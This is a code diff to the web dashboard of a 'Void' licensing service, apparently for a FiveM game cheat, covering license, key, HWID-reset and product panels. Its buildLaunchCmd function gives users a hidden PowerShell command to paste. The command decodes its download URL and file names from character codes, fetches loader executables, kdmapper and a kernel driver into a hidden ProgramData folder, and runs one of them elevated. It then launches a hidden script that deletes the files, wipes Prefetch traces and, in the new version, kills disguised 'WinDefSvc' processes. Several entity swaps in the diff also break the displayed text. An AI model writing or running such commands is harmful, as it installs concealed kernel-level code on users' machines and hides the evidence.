@@ -539,7 +539,7 @@
       </svg>
     </span>ID
   </a>
-  <a href="index.html" class="nav-back">← Back to site</a>
+  <a href="index.html" class="nav-back">&larr; Back to site</a>
 </div>
 
 <div class="layout">
@@ -598,7 +598,7 @@
             <div class="lic-bar-wrap">
               <div class="lic-bar" id="licBar" style="width:0%"></div>
             </div>
-            <div class="lic-days-left" id="licDaysHint">—</div>
+            <div class="lic-days-left" id="licDaysHint">&mdash;</div>
           </div>
 
           <!-- Keys section -->
@@ -608,11 +608,11 @@
           <div class="lic-key-row">
             <span class="lic-key-badge">FIVEM</span>
             <div style="flex:1;min-width:0">
-              <div class="lic-key-val" id="licKeyVal">—</div>
+              <div class="lic-key-val" id="licKeyVal">&mdash;</div>
               <div class="lic-key-sub">Void License Key</div>
             </div>
             <span class="lic-key-plan-badge" id="licKeyPlanBadge">NONE</span>
-            <button class="lic-key-copy" onclick="copyLicKey(this)" title="Copy key">⍘</button>
+            <button class="lic-key-copy" onclick="copyLicKey(this)" title="Copy key">&u2358;</button>
           </div>
 
           <div id="launchCmdSection" style="display:none"></div>
@@ -625,11 +625,11 @@
             <div class="ov-meta">
               <div class="ov-meta-row">
                 <span class="ov-meta-label">Account</span>
-                <span class="ov-meta-val" id="ovMetaUser">—</span>
+                <span class="ov-meta-val" id="ovMetaUser">&mdash;</span>
               </div>
               <div class="ov-meta-row">
                 <span class="ov-meta-label">Discord ID</span>
-                <span class="ov-meta-val" id="ovMetaDiscord">—</span>
+                <span class="ov-meta-val" id="ovMetaDiscord">&mdash;</span>
               </div>
             </div>
             <div class="ov-divider"></div>
@@ -696,7 +696,7 @@
                 <div style="width:10px;height:10px;border-radius:50%;background:#ff5f57;box-shadow:0 0 6px rgba(255,95,87,0.5)"></div>
                 <div style="width:10px;height:10px;border-radius:50%;background:#febc2e;box-shadow:0 0 6px rgba(254,188,46,0.4)"></div>
                 <div style="width:10px;height:10px;border-radius:50%;background:#28c840;box-shadow:0 0 6px rgba(40,200,64,0.5)"></div>
-                <span style="font-size:11px;color:#333;margin-left:8px;font-family:'JetBrains Mono',monospace;letter-spacing:0.5px">void_loader — cmd.exe</span>
+                <span style="font-size:11px;color:#333;margin-left:8px;font-family:'JetBrains Mono',monospace;letter-spacing:0.5px">void_loader &mdash; cmd.exe</span>
               </div>
               <div style="font-size:10px;color:#2a4a2e;font-family:'JetBrains Mono',monospace;letter-spacing:1px;background:rgba(74,222,128,0.06);padding:3px 9px;border-radius:4px;border:1px solid rgba(74,222,128,0.1)">READY</div>
             </div>
@@ -734,7 +734,7 @@
     <div id="productsBox">
       <div class="prod-header">
         <h1>Products</h1>
-        <p>Get a new license — instant delivery to your email</p>
+        <p>Get a new license &mdash; instant delivery to your email</p>
       </div>
       <div class="prod-grid">
 
@@ -848,11 +848,11 @@
           <div class="hwid-meta">
             <div class="hwid-meta-row">
               <span class="hwid-meta-label">Device Status</span>
-              <span class="hwid-meta-val" id="hwidDeviceStatus">—</span>
+              <span class="hwid-meta-val" id="hwidDeviceStatus">&mdash;</span>
             </div>
             <div class="hwid-meta-row">
               <span class="hwid-meta-label">Last Reset</span>
-              <span class="hwid-meta-val" id="hwidLastReset">—</span>
+              <span class="hwid-meta-val" id="hwidLastReset">&mdash;</span>
             </div>
             <div class="hwid-meta-row">
               <span class="hwid-meta-label">Cooldown Period</span>
@@ -869,7 +869,7 @@
         <!-- HWID COOLDOWN -->
         <div class="hwid-card">
           <div class="hwid-card-title">HWID Reset Cooldown</div>
-          <div class="hwid-card-sub">Keys locked for reset — waiting cooldown period</div>
+          <div class="hwid-card-sub">Keys locked for reset &mdash; waiting cooldown period</div>
           <div class="cooldown-empty">
             <div class="cooldown-check">&#9989;</div>
             <span>No keys in cooldown right now</span>
@@ -1052,7 +1052,7 @@ function renderDash(user) {
     avatarEl.textContent = user.username.charAt(0).toUpperCase();
   }
   document.getElementById('ovMetaUser').textContent = user.username;
-  document.getElementById('ovMetaDiscord').textContent = user.discord_id || '—';
+  document.getElementById('ovMetaDiscord').textContent = user.discord_id || '&mdash;';
   document.getElementById('ovLicCount').textContent = (user.plan && user.plan !== 'none' && user.status === 'active') ? '1' : '0';
 
   // License card
@@ -1066,7 +1066,7 @@ function renderDash(user) {
 
     if (user.plan === 'lifetime' || !user.expires_at) {
       document.getElementById('licProgressLeft').textContent = 'Lifetime';
-      document.getElementById('licProgressPct').textContent = '∞';
+      document.getElementById('licProgressPct').textContent = '&infin;';
       document.getElementById('licBar').style.width = '100%';
       document.getElementById('licDaysHint').textContent = 'Never expires';
     } else {
@@ -1078,14 +1078,14 @@ function renderDash(user) {
       document.getElementById('licBar').style.width = `${pct}%`;
       document.getElementById('licDaysHint').textContent = user.expires_at
         ? `Expires ${new Date(user.expires_at).toLocaleDateString('en-GB', { day: 'numeric', month: 'short', year: 'numeric' })}`
-        : '—';
+        : '&mdash;';
     }
   } else {
     licCard.style.display = 'none';
   }
 
   // Key row
-  document.getElementById('licKeyVal').textContent = user.license_key || 'No key — redeem one in Key Settings';
+  document.getElementById('licKeyVal').textContent = user.license_key || 'No key &mdash; redeem one in Key Settings';
   document.getElementById('licKeyPlanBadge').textContent = user.plan ? user.plan.toUpperCase() : 'NONE';
 
   // Launch command — only show when there's an active license key
@@ -1095,7 +1095,7 @@ function renderDash(user) {
     const previewEl = document.getElementById('launchCmdPreview');
     // show truncated preview so user knows what to expect
     const cmd = buildLaunchCmd(user.license_key);
-    previewEl.textContent = cmd.slice(0, 70) + '…';
+    previewEl.textContent = cmd.slice(0, 70) + '&hellip;';
     previewEl.title = cmd; // full cmd on hover
   } else {
     launchSection.style.display = 'none';
@@ -1113,7 +1113,7 @@ function populateHwidSelect() {
     sel.appendChild(opt);
     sel.value = currentUser.license_key;
     document.getElementById('hwidDeviceStatus').textContent = currentUser.hwid_bound ? 'Device linked' : 'No device linked yet';
-    document.getElementById('hwidLastReset').textContent = currentUser.hwid_resets > 0 ? `${currentUser.hwid_resets} reset(s) used` : '—';
+    document.getElementById('hwidLastReset').textContent = currentUser.hwid_resets > 0 ? `${currentUser.hwid_resets} reset(s) used` : '&mdash;';
   }
 }
 
@@ -1166,7 +1166,7 @@ function copyLicKey(btn) {
 
 // -- Obfuscated launcher ————————————————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
-  return "powershell -W H -NoP -NonI -C \"try{$b=-join('104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(',')|ForEach-Object{[chAr][int]$_});$na=-join('108,111,97,100,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nb=-join('108,111,97,100,101,114,50,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nc=-join('109,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nd=-join('107,100,109,97,112,112,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$ne=-join('118,111,105,100,95,100,114,105,118,101,114,46,115,121,115'.Split(',')|ForEach-Object{[chAr][int]$_});$nf=-join('107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;$px=[System.IO.Path]::GetRandomFileName().Replace('.','');$fd=$env:ProgramData+'\\\\Microsoft\\\\Windows\\\\'+$px;$di=New-Item -ItemType Directory -Path $fd -Force;$di.Attributes='Hidden,System';iwr ($b+$na) -OutFile ($fd+'\\\\'+$na) -UseBasicParsing;iwr ($b+$nb) -OutFile ($fd+'\\\\'+$nb) -UseBasicParsing;iwr ($b+$nc) -OutFile ($fd+'\\\\'+$nc) -UseBasicParsing;iwr ($b+$nf) -OutFile ($fd+'\\\\'+$nd) -UseBasicParsing;iwr ($b+$ne) -OutFile ($fd+'\\\\'+$ne) -UseBasicParsing;Start-Process ($fd+'\\\\'+$nb) -WorkingDirectory $fd -Verb RunAs;$wf=$fd+'\\\\w.ps1';$ws=[string]::Concat('$d=',([char]34),$fd,([char]34),';$e=(Get-Date).AddMinutes(15);do{Start-Sleep 3;$p=Get-Process FiveM* -EA 0}while(-not $p -and (Get-Date)-lt $e);if($p){$p|Wait-Process};Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0;if(Test-Path $d){Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0};$pf=''C:\\Windows\\Prefetch'';''LOADER'',''LOADER2'',''M.EXE'',''KDMAPPER'',''VOID_DRIVER''|ForEach-Object{Get-ChildItem $pf -Filter ($_+''*'') -EA 0|Remove-Item -Force -EA 0};Remove-Item ($env:TEMP+''\\\\vdbg.log'') -Force -EA 0;Get-ChildItem $env:TEMP -Filter ''CryptSvc_*.exe'' -EA 0|Remove-Item -Force -EA 0');Set-Content $wf $ws;Start-Process powershell -ArgumentList ('-W H -NoP -NonI -File '+$wf) -WindowStyle Hidden}catch{$_ | Out-File $env:TEMP\\\\vdbg.log -Force}\"";
+  return "powershell -W H -NoP -NonI -C \"try{$b=-join('104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(',')|ForEach-Object{[chAr][int]$_});$na=-join('108,111,97,100,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nb=-join('108,111,97,100,101,114,50,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nc=-join('109,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$nd=-join('107,100,109,97,112,112,101,114,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});$ne=-join('118,111,105,100,95,100,114,105,118,101,114,46,115,121,115'.Split(',')|ForEach-Object{[chAr][int]$_});$nf=-join('107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101'.Split(',')|ForEach-Object{[chAr][int]$_});[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;$px=[System.IO.Path]::GetRandomFileName().Replace('.','');$fd=$env:ProgramData+'\\\\Microsoft\\\\Windows\\\\'+$px;$di=New-Item -ItemType Directory -Path $fd -Force;$di.Attributes='Hidden,System';iwr ($b+$na) -OutFile ($fd+'\\\\'+$na) -UseBasicParsing;iwr ($b+$nb) -OutFile ($fd+'\\\\'+$nb) -UseBasicParsing;iwr ($b+$nc) -OutFile ($fd+'\\\\'+$nc) -UseBasicParsing;iwr ($b+$nf) -OutFile ($fd+'\\\\'+$nd) -UseBasicParsing;iwr ($b+$ne) -OutFile ($fd+'\\\\'+$ne) -UseBasicParsing;Start-Process ($fd+'\\\\'+$nb) -WorkingDirectory $fd -Verb RunAs;$wf=$fd+'\\\\w.ps1';$ws=[string]::Concat('$d=',([char]34),$fd,([char]34),';$e=(Get-Date).AddMinutes(15);do{Start-Sleep 3;$p=Get-Process FiveM* -EA 0}while(-not $p -and (Get-Date)-lt $e);if($p){$p|Wait-Process};Get-Process ''WinDefSvc_*'' -EA 0|Stop-Process -Force -EA 0;Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0;if(Test-Path $d){Start-Sleep 5;Remove-Item $d -Recurse -Force -EA 0};$pf=''C:\\Windows\\Prefetch'';''LOADER'',''LOADER2'',''M.EXE'',''KDMAPPER'',''VOID_DRIVER'',''WINDEFSVC''|ForEach-Object{Get-ChildItem $pf -Filter ($_+''*'') -EA 0|Remove-Item -Force -EA 0};Remove-Item ($env:TEMP+''\\\\vdbg.log'') -Force -EA 0;Get-ChildItem $env:TEMP -Filter ''CryptSvc_*.exe'' -EA 0|Remove-Item -Force -EA 0;Get-ChildItem $env:TEMP -Filter ''WinDefSvc_*.exe'' -EA 0|Remove-Item -Force -EA 0');Set-Content $wf $ws;Start-Process powershell -ArgumentList ('-W H -NoP -NonI -File '+$wf) -WindowStyle Hidden}catch{$_ | Out-File $env:TEMP\\\\vdbg.log -Force}\"";
 }
 
 function doLogout() {
